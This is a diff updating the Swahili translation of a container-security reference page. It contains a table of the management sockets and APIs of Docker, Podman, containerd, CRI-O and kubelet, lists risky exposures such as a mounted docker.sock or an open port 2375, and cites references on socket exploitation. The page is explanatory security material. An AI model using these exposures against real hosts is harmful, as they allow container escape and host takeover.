-| Podman | CLI isiyotegemea daemon kwa chaguo-msingi | Hakuna daemon ya muda mrefu yenye mamlaka ya juu inayohitajika kwa matumizi ya kawaida ya ndani; socket za API bado zinaweza kufichuliwa `podman system service` ikiwashwa | kufichua `podman.sock`, kuendesha service kwa upana, kutumia API ya rootful |
-| containerd | Socket ya ndani yenye mamlaka ya juu | API ya usimamizi hufichuliwa kupitia socket ya ndani na kwa kawaida hutumiwa na zana za kiwango cha juu | kuweka `containerd.sock` kama mount, ufikiaji mpana wa `ctr` au `nerdctl`, kufichua namespaces zenye mamlaka ya juu |
-| CRI-O | Socket ya ndani yenye mamlaka ya juu | Endpoint ya CRI imekusudiwa kutumiwa na vipengele vinavyoaminika vilivyo kwenye node hiyo | kuweka `crio.sock` kama mount, kufichua endpoint ya CRI kwa workloads zisizoaminika |
-| Kubernetes kubelet | API ya usimamizi ya ndani ya node | Kubelet haipaswi kufikiwa kwa upana kutoka kwa Pods; kutegemea authn/authz, ufikiaji unaweza kufichua hali ya pod, credentials na vipengele vya kutekeleza | kuweka socket au certs za kubelet kama mount, auth dhaifu ya kubelet, host networking pamoja na endpoint ya kubelet inayoweza kufikiwa |
+| Docker Engine | Soketi ya Unix ya ndani kwa chaguomsingi | `dockerd` husikiliza kwenye soketi ya ndani na daemon kwa kawaida huendeshwa kwa root | kupachika `/var/run/docker.sock`, kufichua `tcp://...:2375`, TLS dhaifu au kukosekana kwake kwenye `2376` |
+| Podman | CLI isiyo na daemon kwa chaguomsingi | Hakuna daemon ya upendeleo inayohitajika kwa matumizi ya kawaida ya ndani; soketi za API bado zinaweza kufichuliwa wakati `podman system service` imewashwa | kufichua `podman.sock`, kuendesha huduma kwa upana, matumizi ya API yenye root |
+| containerd | Soketi ya ndani yenye upendeleo | API ya usimamizi inayofichuliwa kupitia soketi ya ndani na kwa kawaida hutumiwa na zana za kiwango cha juu | kuweka `containerd.sock` kama mount, ufikiaji mpana wa `ctr` au `nerdctl`, kufichua nafasi za majina zenye upendeleo |
+| CRI-O | Soketi ya ndani yenye upendeleo | Endpoint ya CRI imekusudiwa kwa vipengele vinavyoaminika vya ndani ya nodi | kuweka `crio.sock` kama mount, kufichua endpoint ya CRI kwa workloads zisizoaminika |
+| Kubelet ya Kubernetes | API ya usimamizi ya ndani ya nodi | Kubelet haipaswi kufikiwa kwa upana kutoka kwa Pods; ufikiaji unaweza kufichua hali ya pod, vitambulisho na vipengele vya utekelezaji, kutegemea authn/authz | kuweka soketi au vyeti vya kubelet kama mount, uthibitishaji dhaifu wa kubelet, mtandao wa host pamoja na endpoint ya kubelet inayofikika |
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [unyonyaji wa socket ya containerd, sehemu ya 1](https://thegreycorner.com/2025/02/12/containerd-socket-exploitation-part-1.html)
+- [1] [Unyonyaji wa soketi ya containerd, sehemu ya 1](https://thegreycorner.com/2025/02/12/containerd-socket-exploitation-part-1.html)
 - [2] [Hatari za kukwepa Kubernetes API Server](https://kubernetes.io/docs/concepts/security/api-server-bypass-risks/)
-{{#include ../../../banners/hacktricks-training.md}}
+- [3] [Ilani ya usalama ya Portainer - Kukwepa kizuizi cha bind-mount kupitia HostConfig.Mounts](https://github.com/portainer/portainer/security/advisories/GHSA-7fw3-x4r2-g7wc)
+- [4] [Securelist - Usalama wa uboreshaji wa vifaa: Visa vya ransomware vya ESXi na Proxmox](https://securelist.com/virtualization-security-esxi-and-proxmox-ransomware-cases/121819)
